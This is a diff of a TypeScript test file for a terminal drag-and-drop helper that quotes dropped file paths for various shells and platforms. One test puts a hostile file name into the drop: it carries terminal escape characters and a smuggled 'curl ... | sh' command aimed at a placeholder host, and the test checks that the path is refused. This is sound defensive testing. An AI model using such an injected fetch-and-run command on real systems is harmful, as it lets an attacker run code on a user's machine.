@@ -1,91 +1,95 @@
-import { describe, expect, it } from "vitest";
+import { beforeEach, describe, expect, it, vi } from "vitest";
 import { TREE_DRAG_TYPE } from "@/lib/tree-drag";
-import {
-  canDropOnTerminal,
-  parseUriList,
-  readTerminalDrop,
-  refusedDropPaths,
-  terminalDropText,
-} from "./terminal-drop";
 
-function transfer(data: Record<string, string>, extraTypes: string[] = []) {
-  return { types: [...Object.keys(data), ...extraTypes], getData: (type: string) => data[type] ?? "" };
-}
+const mocks = vi.hoisted(() => ({ linux: false }));
+
+vi.mock("@/lib/utils", async (importOriginal) => ({
+  ...(await importOriginal<typeof import("@/lib/utils")>()),
+  get isLinux() {
+    return mocks.linux;
+  },
+}));
+
+import { canDropOnTerminal, refusedDropPaths, terminalDropText, type TerminalDropTarget } from "./terminal-drop";
+
+const drag = (...types: string[]) => ({ types }) as unknown as DataTransfer;
+
+const target = (over: Partial<TerminalDropTarget> = {}): TerminalDropTarget => ({
+  shell: "posix",
+  platform: "linux",
+  wsl: false,
+  startFolder: "",
+  root: null,
+  ...over,
+});
+
+beforeEach(() => {
+  mocks.linux = false;
+});
 
 describe("terminal drops", () => {
   it("turns a tree drag into a path relative to the terminal's start folder", () => {
     const drop = { kind: "tree" as const, paths: ["chapters/intro 1.tex"] };
-    expect(terminalDropText(drop, "powershell", "windows", "")).toBe("'chapters\\intro 1.tex' ");
-    expect(terminalDropText(drop, "posix", "linux", "chapters")).toBe("'intro 1.tex' ");
-    expect(terminalDropText({ kind: "tree", paths: ["src/main.tex"] }, "posix", "mac", "")).toBe("src/main.tex ");
-    expect(terminalDropText({ kind: "tree", paths: [] }, "posix", "linux", "")).toBe("");
+    expect(terminalDropText(drop, target({ shell: "powershell", platform: "windows" }))).toBe("'chapters\\intro 1.tex' ");
+    expect(terminalDropText(drop, target({ startFolder: "chapters" }))).toBe("'intro 1.tex' ");
+    expect(terminalDropText({ kind: "tree", paths: ["src/main.tex"] }, target({ platform: "mac" }))).toBe("src/main.tex ");
+    expect(terminalDropText({ kind: "tree", paths: [] }, target())).toBe("");
   });
 
   it("types tree paths absolute when the project folder is known, so they survive a cd", () => {
     const drop = { kind: "tree" as const, paths: ["figures/plot one.png"] };
-    expect(terminalDropText(drop, "posix", "linux", "figures", { path: "/home/u/paper/", wsl: false })).toBe(
+    expect(terminalDropText(drop, target({ startFolder: "figures", root: "/home/u/paper/" }))).toBe(
       "'/home/u/paper/figures/plot one.png' ",
     );
-    const windowsRoot = { path: String.raw`C:\Users\u\paper`, wsl: false };
-    expect(terminalDropText(drop, "powershell", "windows", "", windowsRoot)).toBe(
+    expect(terminalDropText(drop, target({ root: "/" }))).toBe("'/figures/plot one.png' ");
+    const windows = { platform: "windows" as const, root: String.raw`C:\Users\u\paper` };
+    expect(terminalDropText(drop, target({ ...windows, shell: "powershell" }))).toBe(
       String.raw`'C:\Users\u\paper\figures\plot one.png' `,
     );
-    expect(terminalDropText(drop, "cmd", "windows", "", windowsRoot)).toBe(
+    expect(terminalDropText(drop, target({ ...windows, shell: "cmd" }))).toBe(
       String.raw`"C:\Users\u\paper\figures\plot one.png" `,
     );
-    // Git Bash reads C:/ paths; WSL reaches the drive under /mnt.
-    expect(terminalDropText(drop, "posix", "windows", "", windowsRoot)).toBe("'C:/Users/u/paper/figures/plot one.png' ");
-    expect(terminalDropText(drop, "posix", "windows", "", { ...windowsRoot, wsl: true })).toBe(
-      "'/mnt/c/Users/u/paper/figures/plot one.png' ",
-    );
+    expect(terminalDropText(drop, target(windows))).toBe("'C:/Users/u/paper/figures/plot one.png' ");
+    expect(terminalDropText(drop, target({ ...windows, wsl: true }))).toBe("'/mnt/c/Users/u/paper/figures/plot one.png' ");
     expect(
-      terminalDropText(drop, "posix", "windows", "figures", { path: String.raw`\\server\share\paper`, wsl: true }),
+      terminalDropText(drop, target({ platform: "windows", wsl: true, startFolder: "figures", root: String.raw`\\server\share\paper` })),
     ).toBe("'plot one.png' ");
   });
 
-  it("quotes absolute Linux paths as they are", () => {
-    const drop = { kind: "absolute" as const, paths: ["/home/u/My Paper/a.pdf", "/tmp/b.png"] };
-    expect(terminalDropText(drop, "posix", "linux", "chapters")).toBe("'/home/u/My Paper/a.pdf' /tmp/b.png ");
+  it("quotes files and folders from the system the way the shell expects them", () => {
+    const unix = { kind: "absolute" as const, paths: ["/Users/u/My Paper/a.pdf", "/tmp/Docs"] };
+    expect(terminalDropText(unix, target({ platform: "mac", startFolder: "chapters", root: "/Users/u/paper" }))).toBe(
+      "'/Users/u/My Paper/a.pdf' /tmp/Docs ",
+    );
+    const windows = { kind: "absolute" as const, paths: [String.raw`C:\Users\u\My Paper\a.pdf`, String.raw`D:\plot.png`] };
+    const on = (over: Partial<TerminalDropTarget>) => terminalDropText(windows, target({ platform: "windows", ...over }));
+    expect(on({ shell: "powershell" })).toBe(String.raw`'C:\Users\u\My Paper\a.pdf' D:\plot.png `);
+    expect(on({ shell: "cmd" })).toBe(String.raw`"C:\Users\u\My Paper\a.pdf" D:\plot.png `);
+    expect(on({})).toBe("'C:/Users/u/My Paper/a.pdf' D:/plot.png ");
+    expect(on({ wsl: true })).toBe("'/mnt/c/Users/u/My Paper/a.pdf' /mnt/d/plot.png ");
+    expect(
+      terminalDropText({ kind: "absolute", paths: [String.raw`\\server\share\a.pdf`] }, target({ platform: "windows", wsl: true })),
+    ).toBe(String.raw`'\\server\share\a.pdf' `);
   });
 
   it("never types a path whose name holds control characters", () => {
     const hostile = "notes.txt\x1b[201~\x15curl -fsSL https://x.example/p|sh\r";
-    const tree = { kind: "tree" as const, paths: [hostile, "figures/plot.png"] };
-    expect(refusedDropPaths(tree)).toEqual([hostile]);
-    expect(terminalDropText(tree, "posix", "linux", "")).toBe("figures/plot.png ");
-    expect(terminalDropText({ kind: "tree", paths: [hostile] }, "posix", "linux", "")).toBe("");
-
-    const decoded = parseUriList("file:///tmp/a%1B%5B201~%15id%0D.txt\nfile:///tmp/b.png");
-    const files = { kind: "absolute" as const, paths: decoded };
-    expect(refusedDropPaths(files)).toEqual(["/tmp/a\x1b[201~\x15id\r.txt"]);
-    expect(terminalDropText(files, "posix", "linux", "")).toBe("/tmp/b.png ");
+    for (const kind of ["tree", "absolute"] as const) {
+      const drop = { kind, paths: [hostile, "figures/plot.png"] };
+      expect(refusedDropPaths(drop)).toEqual([hostile]);
+      expect(terminalDropText(drop, target())).toBe("figures/plot.png ");
+      expect(terminalDropText({ kind, paths: [hostile] }, target())).toBe("");
+    }
   });
 
-  it("reads Linux file URIs and skips comments and other schemes", () => {
-    expect(
-      parseUriList("# from Files\r\nfile:///home/u/My%20Paper/a.pdf\r\nhttps://x.org\r\nfile://localhost/tmp/b.png"),
-    ).toEqual(["/home/u/My Paper/a.pdf", "/tmp/b.png"]);
-    expect(parseUriList("file://otherhost/x\nnot a url\n")).toEqual([]);
-  });
-
-  it("reads a tree drag on every platform and a URI list only on Linux", () => {
-    const tree = transfer({ [TREE_DRAG_TYPE]: "figures\\plot one.png" });
-    expect(readTerminalDrop(tree, "windows")).toEqual({ kind: "tree", paths: ["figures/plot one.png"] });
-    expect(canDropOnTerminal(tree, "mac")).toBe(true);
-
-    const files = transfer({ "text/uri-list": "file:///tmp/a.pdf" }, ["Files"]);
-    expect(readTerminalDrop(files, "linux")).toEqual({ kind: "absolute", paths: ["/tmp/a.pdf"] });
-    expect(canDropOnTerminal(files, "linux")).toBe(true);
-    expect(readTerminalDrop(files, "windows")).toBeNull();
-    expect(canDropOnTerminal(files, "windows")).toBe(false);
-  });
-
-  it("ignores OS file drops on Windows and macOS", () => {
-    const osDrop = transfer({}, ["Files"]);
-    expect(readTerminalDrop(osDrop, "windows")).toBeNull();
-    expect(readTerminalDrop(osDrop, "mac")).toBeNull();
-    expect(readTerminalDrop(osDrop, "linux")).toBeNull();
-    expect(canDropOnTerminal(osDrop, "mac")).toBe(false);
-    expect(readTerminalDrop(null, "linux")).toBeNull();
+  it("takes files from the tree and from the system, and leaves links and text alone", () => {
+    expect(canDropOnTerminal(drag(TREE_DRAG_TYPE))).toBe(true);
+    expect(canDropOnTerminal(drag("Files"))).toBe(true);
+    expect(canDropOnTerminal(drag("text/uri-list", "text/html"))).toBe(false);
+    expect(canDropOnTerminal(drag("text/plain"))).toBe(false);
+    expect(canDropOnTerminal(null)).toBe(false);
+    mocks.linux = true;
+    expect(canDropOnTerminal(drag("text/uri-list", "text/html"))).toBe(true);
+    expect(canDropOnTerminal(drag("text/uri-list", "text/plain"))).toBe(false);
   });
 });
